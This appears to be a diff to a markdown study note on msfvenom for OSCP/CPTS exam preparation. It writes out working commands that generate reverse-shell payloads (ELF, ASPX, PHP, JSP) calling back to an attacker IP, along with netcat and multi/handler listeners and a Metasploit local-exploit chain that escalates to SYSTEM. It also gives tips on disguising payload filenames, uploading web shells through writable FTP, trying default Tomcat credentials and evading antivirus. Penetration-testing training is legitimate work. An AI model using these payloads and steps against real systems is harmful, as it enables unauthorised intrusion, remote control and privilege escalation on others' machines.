@@ -1,5 +1,7 @@
 # msfvenom - Payload Generation
 
+> **Contents** [[#Core Syntax]] · [[#Flag Reference|Flags]] · [[#Staged vs Stageless — When to Choose|Staged vs stageless]] · [[#Discovery Commands]] · [[#Common Payloads by Platform|Payloads]] ([[#Windows]] · [[#Linux]] · [[#Web Shells]]) · [[#Encoding]] · [[#Catching the Connection — multi/handler|multi/handler]] · [[#Next — Privesc with a Local Exploit|Local exploit]] · [[#Format Quick Reference]] · [[#Exam Tips (OSCP / CPTS)|Exam Tips]]
+
 ## What is msfvenom?
 
 msfvenom is a standalone command-line tool that generates payloads outside of msfconsole. Use it when there is no Metasploit exploit module for your situation and you need to create a payload file to deliver manually.
@@ -7,6 +9,15 @@ msfvenom is a standalone command-line tool that generates payloads outside of ms
 **msfconsole exploit** → Metasploit handles packaging and delivery automatically **msfvenom** → You generate the payload, deliver it yourself, catch the connection with `multi/handler`
 
 > msfvenom replaced two older tools: `msfpayload` (generation) and `msfencode` (encoding). Both were merged into msfvenom in 2015. Ignore any tutorials referencing the old tools.
+
+> **OSCP — plain shell or Meterpreter?**
+> 
+> |Payload|Catch with|Counts as your one Metasploit use?|
+> |---|---|---|
+> |`…/shell_reverse_tcp` (stageless **shell**)|`nc -lvnp <port>`|**No**: msfvenom + netcat is fine on any machine|
+> |`…/meterpreter…` or any **staged** payload (`/shell/reverse_tcp`)|`multi/handler` only|**Yes**|
+> 
+> So for OSCP: default to **stageless `shell_reverse_tcp` + `nc`**. Meterpreter payloads are for your one Metasploit machine, and for CPTS (no limit).
 
 ---
 
@@ -54,6 +65,20 @@ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f e
 |`LHOST=`|Your listener IP (payload option, not a flag)|`LHOST=10.10.14.1`|
 |`LPORT=`|Your listener port (payload option, not a flag)|`LPORT=4444`|
 
+**Reading msfvenom's output:**
+
+```
+[-] No platform was selected, choosing Msf::Module::Platform::Linux from the payload   ← fine, taken from -p
+[-] No arch selected, selecting arch: x64 from the payload                              ← CHECK this matches the target
+No encoder specified, outputting raw payload
+Payload size: 74 bytes
+Final size of elf file: 194 bytes                                                       ← file written
+```
+
+> **Architecture trap:** a payload name **without** `x64` is **32-bit**. `windows/shell_reverse_tcp` → `selecting arch: x86`. A 32-bit payload usually runs on 64-bit Windows, but 64-bit-only situations (exploits against 64-bit processes, some service binaries) need `windows/x64/…`. Check the target (`systeminfo`, `uname -m`) and say `x64` explicitly when it is.
+
+> `-o shell.elf` and `> shell.elf` do the same thing (HTB uses `>`). `-o` avoids an empty file if the command fails.
+
 > `LHOST` and `LPORT` are payload options, not flags — no `-` prefix. Check what a payload requires with `msfvenom -p <payload> --list-options`.
 
 ---
@@ -68,6 +93,8 @@ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=10.10.14.1 LPORT=4444 -f e
 |**Example**|`meterpreter/reverse_tcp`|`meterpreter_reverse_tcp`|
 
 **Rule:** Generating a standalone file with msfvenom? **Use stageless** (underscore). Working inside msfconsole? Either works, staged is the default.
+
+**Spotting it in the name:** each `/` after the platform/arch is a separate stage. `windows/meterpreter/reverse_tcp` = staged · `windows/meterpreter_reverse_tcp` = stageless. Not sure? `msfvenom -l payloads | grep <name>`: the description says `(staged)` or `(stageless)`.
 
 **Choose staged when:**
 
@@ -140,6 +167,10 @@ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=<ip> LPORT=4444 -f c
 ### Linux
 
 ```bash
+# Plain shell — ELF, catch with nc (OSCP-safe)
+msfvenom -p linux/x64/shell_reverse_tcp LHOST=<ip> LPORT=443 -f elf -o shell.elf
+#   attacker: sudo nc -lvnp 443  ·  target: chmod +x shell.elf && ./shell.elf
+
 # Meterpreter reverse shell — ELF
 msfvenom -p linux/x64/meterpreter_reverse_tcp LHOST=<ip> LPORT=4444 -f elf -o shell.elf
 # After transfer: chmod +x shell.elf && ./shell.elf
@@ -155,8 +186,11 @@ msfvenom -p linux/x64/shell_reverse_tcp LHOST=<ip> LPORT=4444 -f elf -o shell.el
 msfvenom -p php/meterpreter_reverse_tcp LHOST=<ip> LPORT=4444 -f raw -o shell.php
 # Check the file starts with <?php — remove comment markers if needed
 
-# ASPX (Windows IIS / .NET)
+# ASPX (Windows IIS / .NET) — clue: aspnet_client folder in the web root / FTP root
 msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=<ip> LPORT=4444 -f aspx -o shell.aspx
+# OSCP-safe ASPX: plain shell, catch with nc
+msfvenom -p windows/shell_reverse_tcp LHOST=<ip> LPORT=4444 -f aspx -o shell.aspx
+# Trigger: browse to http://<target>/shell.aspx → BLANK page = normal, check your listener
 
 # JSP (Java web servers)
 msfvenom -p java/meterpreter/reverse_tcp LHOST=<ip> LPORT=4444 -f jsp -o shell.jsp
@@ -244,7 +278,7 @@ The shikata_ga_nai decoder stub itself is a known signature. Encoding with 10 it
 - **Bad character removal** in buffer overflow exploits where certain bytes break the delivery channel
 - **Format compliance** when a delivery channel has character set restrictions
 
-> If you need real AV evasion, look beyond msfvenom — custom loaders, process injection, AMSI bypass, and payload obfuscation tools are the path forward. These are advanced topics beyond eJPT scope.
+> If you need real AV evasion, look beyond msfvenom — custom loaders, process injection, AMSI bypass, and payload obfuscation tools are the path forward. Not needed for OSCP or CPTS.
 
 ---
 
@@ -326,6 +360,35 @@ sessions -i 1
 meterpreter >
 ```
 
+### Next — Privesc with a Local Exploit
+
+Web shells land as a low-privilege service user (`IIS APPPOOL\Web`, `www-data`). Use the session for a local exploit:
+
+```bash
+# ── ATTACKER MACHINE (msfconsole) ─────────────────────────────
+# 1. Check who/what you are, then park the session
+getuid                                     # IIS APPPOOL\Web → low priv
+sysinfo                                    # note x86 / x64
+background
+# 2. List candidate local exploits
+use post/multi/recon/local_exploit_suggester
+set SESSION 1
+run
+# 3. Try the hits top-down, e.g.:
+use exploit/windows/local/ms10_015_kitrap0d
+set SESSION 1
+set LHOST tun0
+# NEW port: your first handler may still hold 4444
+set LPORT 4445
+run
+# 4. New session opens
+getuid                                     # NT AUTHORITY\SYSTEM
+```
+
+> **Not every hit works.** Checks aren't 100% accurate. Move down the list when one fails. `bypassuac_*` hits fail for service accounts: UAC bypass needs a user who is already a local admin. **OSCP:** handler + suggester + local exploit all count as your one Metasploit machine. More on reading the suggester output → [[metasploit_post]] (Local exploit through an existing session).
+
+> **Session opens then dies right away** (`Reason: Died`)? Common for web shells: the web server process (IIS app pool, `w3wp.exe`) kills or recycles it. Set `set AutoRunScript post/windows/manage/migrate` on the handler so it moves into another process on arrival, then trigger again. Also check the arch (x86 vs x64) and staged vs stageless match.
+
 > **Start the handler before executing the payload** — if the payload connects back before your handler is listening, the connection is dropped and you'll need to re-execute the payload.
 
 ---
@@ -348,12 +411,16 @@ meterpreter >
 
 ---
 
-## eJPT Tips
+## Exam Tips (OSCP / CPTS)
 
+- **OSCP: stageless `shell_reverse_tcp` + `nc` on every machine.** Meterpreter payloads and `multi/handler` count as your one Metasploit machine.
+- **CPTS:** no limit, Meterpreter + `multi/handler` is fine everywhere.
+- **Delivering the file:** upload (web, FTP, SMB, `scp`) → make it executable (`chmod +x` on Linux) → run it (browse to it, command injection, cron, service). Name it something harmless-looking (`backup.elf`, `update.exe`). A raw msfvenom `.exe` is caught by Windows Defender almost every time: see [[shells]] (Defender) for options.
+- **Writable FTP + web server on the same root = upload a shell, browse to it.** `aspnet_client` → `.aspx` · PHP app → `.php`. Full flow → [[metasploit_enumeration]] (FTP + IIS).
 - **Stageless for standalone files** — when generating a file with msfvenom for manual delivery, always use the underscore (`_`) variant. Staged payloads need a reliable second connection to download the stage; standalone files don't always get one.
 - **PHP shell — check the opening tag** — msfvenom sometimes outputs `/*<?php /**/` as the opening. If the web server doesn't execute it, open the file and fix it to `<?php`.
-- **`--list-options` before generating** — confirm which options a payload requires before running the full command. Some payloads have additional required options beyond `LHOST` and `LPORT`.
+- **`--list-options` before generating** — confirm which options a payload requires before running the full command.
 - **`chmod +x` on Linux ELF files** — always required before executing. Transfer doesn't preserve execute permission.
 - **WAR files for Tomcat** — if you find a Tomcat Manager interface, try default creds (`admin:admin`, `tomcat:tomcat`, `admin:s3cr3t`). If you get in, deploy a WAR shell directly through the UI.
 - **multi/handler payload must match exactly** — if the connection arrives but drops immediately, the payload type in your handler doesn't match what msfvenom generated. Check staged vs stageless (`/` vs `_`).
-- **Encoding for bad characters only** — don't waste time encoding payloads hoping to bypass AV in exam labs. Use encoding only when a specific bad character is causing your exploit to break.
+- **Encoding for bad characters only** — don't encode payloads hoping to bypass AV. Use encoding only when a specific bad character is causing your exploit to break.
